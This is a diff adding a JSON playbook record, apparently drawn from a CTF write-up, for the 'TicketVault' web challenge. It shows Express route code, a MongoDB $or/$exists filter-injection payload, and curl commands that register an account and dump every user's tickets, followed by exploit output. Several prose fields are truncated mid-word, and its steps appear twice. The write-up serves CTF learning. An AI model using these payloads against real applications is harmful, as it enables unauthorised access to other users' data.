@@ -1,0 +1,305 @@
+{
+  "id": "legeek117-battlectf2026-writeups-f9ae58594a37",
+  "technique_id": "TECH-C4B48CF905DF728F",
+  "name": "TicketVault — Writeup",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "idor",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "mongodb"
+  ],
+  "technologies": [
+    "Express",
+    "Python"
+  ],
+  "description": "TicketVault is a small internal \"support portal\" built with Express + MongoDB + express-session. Each user registers, logs in, creates tickets (subject/content) and can only view their own tickets. The hint says the admin has a ticket containing the flag, and points at the ticket-fetch route and access-control logic. Provided source: server.js + package.json (no db.js / utils/sanitize.js / utils/ticketFilter.js were included, so those had to be inferred/confirmed against the live server).",
+  "concept": "By experimentation against the live /tickets/search endpoint (two test accounts, each with one distinctively-named ticket) I determined exactly how the scoping breaks: Supplying filter={\"owner\":\"\"} did not work — the server still only returned the caller's own ticket. So a direct top-level owner key in the attacker's JSON gets overridden/ignored by the forced scope (e.g. { ...parsedFilter, owner: session.username }, or an explicit re-assignment after parsing). Supplying a filter containing a MongoDB operator key at the top level, specifically $or, bypassed the scoping entirely: GET /tickets/search?filter={\"$or\":[{\"owner\":\"\"},{\"owner\":\"\"}]} returned both users' tickets — i.e. as soon as $or i",
+  "objective": "Reproduce the documented solution for TicketVault — Writeup and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Recon",
+    "Recon (command 2)",
+    "Vulnerability",
+    "Exploit"
+  ],
+  "flag_method": {
+    "method": "(Confirmed in the ticket titled \"Root cause analysis - incident 2024-03\", owner: admin, content: \"Postmortem notes for the March incident. Access recovery token: <REDACTED_SECRET>\")",
+    "location": "Flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [
+    "Never pass user-supplied filter objects to a database driver,",
+    "If scoping must be merged with a user filter, make the ownership",
+    "Add tests asserting that /tickets/search never returns documents"
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/ticketvault.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/web/ticketvault.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:01:09.777777+00:00",
+    "content_sha256": "b46678b88b5e87b7eb6224acbc16389ce9c40cd17366353a360a53557835d42b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "70b6aeae59071d3d291b0e111bba93f0e02d7df74244d91fd2a556054e9948bb",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 5,
+          "kind": "bash",
+          "error": "bash: line 4: unexpected EOF while looking for matching `''"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/ticketvault.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/ticketvault.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:01:09.777813+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TicketVault — Writeup",
+      "idor",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "mongodb"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "recon",
+      "phase": "recon",
+      "title": "Recon",
+      "action": "Reading server.js, the relevant routes are: /tickets hard-codes { owner: req.session.username } — that route is safe. /tickets/search, however, delegates the whole filter construction to buildScopedFilter(req) from utils/ticketFilter.js (not included in the handout, so its behavior had to be probed against the live app). The rendered /tickets page revealed an \"Advanced filter (JSON, power users)\" input bound to a filter query parameter: This is a classic shape for a NoSQL filter-injection / brok",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.get('/tickets', requireAuth, async (req, res) => {\n  const db = getDb();\n  const tickets = await db.collection('tickets').find({ owner: req.session.username }).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: '' });\n});\n\napp.get('/tickets/search', requireAuth, async (req, res) => {\n  const db = getDb();\n  const filter = buildScopedFilter(req);\n  const tickets = await db.collection('tickets').find(filter).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: req.query.q || '' });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "recon-command-2",
+      "phase": "recon",
+      "title": "Recon (command 2)",
+      "action": "Reading server.js, the relevant routes are: /tickets hard-codes { owner: req.session.username } — that route is safe. /tickets/search, however, delegates the whole filter construction to buildScopedFilter(req) from utils/ticketFilter.js (not included in the handout, so its behavior had to be probed against the live app). The rendered /tickets page revealed an \"Advanced filter (JSON, power users)\" input bound to a filter query parameter: This is a classic shape for a NoSQL filter-injection / brok\n\nDocumented artifact:\n\n  \n  \n    Advanced filter (JSON, power users)\n    \n  \n  Search",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "By experimentation against the live /tickets/search endpoint (two test accounts, each with one distinctively-named ticket) I determined exactly how the scoping breaks: Supplying filter={\"owner\":\"\"} did not work — the server still only returned the caller's own ticket. So a direct top-level owner key in the attacker's JSON gets overridden/ignored by the forced scope (e.g. { ...parsedFilter, owner: session.username }, or an explicit re-assignment after parsing). Supplying a filter containing a Mon\n\nDocumented artifact:\nGET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returned the caller's own ticket.",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "1. Register a throwaway account (no privileges needed beyond authentication — requireAuth only checks req.session.username is set). 2. Request /tickets/search with a filter query parameter containing a top-level $or clause that matches all documents. 3. Parse the HTML response for the ticket whose owner is exactly admin. Full automated PoC: /home/le_geek/bugpwn/TicketVault/exploit.py Note: the dumped ticket list also contained several decoy/\"canary\" tickets planted by other competitors (owners l",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1. Register\ncurl -s -c ck.txt -X POST http://{target_ip}:3001/register \\\n  -d \"username=exploit_user&password=<REDACTED_SECRET>\"\n\n# 2. Dump every ticket via the $or-based scope bypass\ncurl -s -G -b ck.txt \"http://{target_ip}:3001/tickets/search\" \\\n  --data-urlencode 'filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}' \\\n  -o alltickets.html\n\n# 3. Extract admin's ticket\ngrep -i -B2 -A2 'owner: admin<' alltickets.html",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "1. Register a throwaway account (no privileges needed beyond authentication — requireAuth only checks req.session.username is set). 2. Request /tickets/search with a filter query parameter containing a top-level $or clause that matches all documents. 3. Parse the HTML response for the ticket whose owner is exactly admin. Full automated PoC: /home/le_geek/bugpwn/TicketVault/exploit.py Note: the dumped ticket list also contained several decoy/\"canary\" tickets planted by other competitors (owners l",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -I exploit.py http://{target_ip}:3001\n[+] Registered/logged in as exploit_279744\n[+] Requesting: http://{target_ip}:3001/tickets/search?filter=%7B%22%24or%22...\n[!] Found admin's ticket:\n    subject: Root cause analysis - incident 2024-03\n    content: Postmortem notes for the March incident. Access recovery token: <REDACTED_SECRET>\n\n[FLAG] <REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "(Confirmed in the ticket titled \"Root cause analysis - incident 2024-03\", owner: admin, content: \"Postmortem notes for the March incident. Access recovery token: <REDACTED_SECRET>\")\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "recon",
+      "phase": "recon",
+      "title": "Recon",
+      "action": "Reading server.js, the relevant routes are: /tickets hard-codes { owner: req.session.username } — that route is safe. /tickets/search, however, delegates the whole filter construction to buildScopedFilter(req) from utils/ticketFilter.js (not included in the handout, so its behavior had to be probed against the live app). The rendered /tickets page revealed an \"Advanced filter (JSON, power users)\" input bound to a filter query parameter: This is a classic shape for a NoSQL filter-injection / brok",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.get('/tickets', requireAuth, async (req, res) => {\n  const db = getDb();\n  const tickets = await db.collection('tickets').find({ owner: req.session.username }).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: '' });\n});\n\napp.get('/tickets/search', requireAuth, async (req, res) => {\n  const db = getDb();\n  const filter = buildScopedFilter(req);\n  const tickets = await db.collection('tickets').find(filter).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: req.query.q || '' });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "recon-command-2",
+      "phase": "recon",
+      "title": "Recon (command 2)",
+      "action": "Reading server.js, the relevant routes are: /tickets hard-codes { owner: req.session.username } — that route is safe. /tickets/search, however, delegates the whole filter construction to buildScopedFilter(req) from utils/ticketFilter.js (not included in the handout, so its behavior had to be probed against the live app). The rendered /tickets page revealed an \"Advanced filter (JSON, power users)\" input bound to a filter query parameter: This is a classic shape for a NoSQL filter-injection / brok\n\nDocumented artifact:\n\n  \n  \n    Advanced filter (JSON, power users)\n    \n  \n  Search",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "By experimentation against the live /tickets/search endpoint (two test accounts, each with one distinctively-named ticket) I determined exactly how the scoping breaks: Supplying filter={\"owner\":\"\"} did not work — the server still only returned the caller's own ticket. So a direct top-level owner key in the attacker's JSON gets overridden/ignored by the forced scope (e.g. { ...parsedFilter, owner: session.username }, or an explicit re-assignment after parsing). Supplying a filter containing a Mon\n\nDocumented artifact:\nGET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returned the caller's own ticket.",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "1. Register a throwaway account (no privileges needed beyond authentication — requireAuth only checks req.session.username is set). 2. Request /tickets/search with a filter query parameter containing a top-level $or clause that matches all documents. 3. Parse the HTML response for the ticket whose owner is exactly admin. Full automated PoC: /home/le_geek/bugpwn/TicketVault/exploit.py Note: the dumped ticket list also contained several decoy/\"canary\" tickets planted by other competitors (owners l",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1. Register\ncurl -s -c ck.txt -X POST http://{target_ip}:3001/register \\\n  -d \"username=exploit_user&password=<REDACTED_SECRET>\"\n\n# 2. Dump every ticket via the $or-based scope bypass\ncurl -s -G -b ck.txt \"http://{target_ip}:3001/tickets/search\" \\\n  --data-urlencode 'filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}' \\\n  -o alltickets.html\n\n# 3. Extract admin's ticket\ngrep -i -B2 -A2 'owner: admin<' alltickets.html",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "1. Register a throwaway account (no privileges needed beyond authentication — requireAuth only checks req.session.username is set). 2. Request /tickets/search with a filter query parameter containing a top-level $or clause that matches all documents. 3. Parse the HTML response for the ticket whose owner is exactly admin. Full automated PoC: /home/le_geek/bugpwn/TicketVault/exploit.py Note: the dumped ticket list also contained several decoy/\"canary\" tickets planted by other competitors (owners l",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -I exploit.py http://{target_ip}:3001\n[+] Registered/logged in as exploit_279744\n[+] Requesting: http://{target_ip}:3001/tickets/search?filter=%7B%22%24or%22...\n[!] Found admin's ticket:\n    subject: Root cause analysis - incident 2024-03\n    content: Postmortem notes for the March incident. Access recovery token: <REDACTED_SECRET>\n\n[FLAG] <REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "(Confirmed in the ticket titled \"Root cause analysis - incident 2024-03\", owner: admin, content: \"Postmortem notes for the March incident. Access recovery token: <REDACTED_SECRET>\")\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:01:10.514279+00:00",
+  "updated_at": "2026-11-26T18:01:10.514293+00:00"
+}
